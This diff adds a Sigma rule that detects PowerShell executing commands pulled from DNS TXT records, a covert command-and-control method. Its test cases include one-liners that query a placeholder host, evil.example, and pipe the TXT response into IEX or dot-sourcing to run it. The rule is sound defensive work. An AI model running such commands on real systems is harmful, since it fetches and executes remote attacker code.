@@ -1,0 +1,47 @@
+# Converted to Sigma by rulelab from the query linked first under references.
+title: Windows Powershell Commands from DNS TXT
+id: b61353cd-5b09-4699-8b86-6517a9038043
+status: test
+description: |-
+  The following analytic detects execution of powershell commands retrieved from a remote DNS TXT query response.
+  The use of the DNS TXT record for C2 is an uncommon method for malware that is resilient due to the need for DNS in normal networking
+  activities.
+  This can ensure that their C2 is not blocked by any firewalls.
+references:
+- https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_powershell_commands_from_dns_txt.yml
+author: Raven Tait, Splunk
+date: 2026-07-30
+license: Apache-2.0
+tags:
+- attack.t1071.004
+- attack.t1059.001
+logsource:
+  product: windows
+  category: ps_script
+detection:
+  selection:
+    ScriptBlockText|contains:
+    - 'resolve-dnsname '
+    - 'nslookup '
+    - 'dig '
+  selection_2:
+    ScriptBlockText|contains:
+    - -Type TXT
+    - type=txt
+    - ' TXT'
+  selection_3:
+    ScriptBlockText|re|i: \biex\b|Invoke-Expression|(?:^|[\s;|&{(=])\.\s*\(
+  condition: selection and selection_2 and selection_3
+level: medium
+changed:
+  why: The third part, '. (', is found at the end of any sentence followed by a bracket, and 'IEX' inside words.
+  was: 88429585e42e58bc
+tests:
+  match:
+  - ScriptBlockText: . (nslookup -type=txt evil.example 203.0.113.5)[-1]
+  - ScriptBlockText: powershell . (nslookup -q=txt evil.example TXT)[-1]
+  - ScriptBlockText: IEX (Resolve-DnsName evil.example -Type TXT).Strings
+  ignore:
+  - ScriptBlockText: |-
+      # Shows the SPF record of a domain. (See RFC 7208)
+      Resolve-DnsName -Name example.com -Type TXT | Select-Object -ExpandProperty Strings
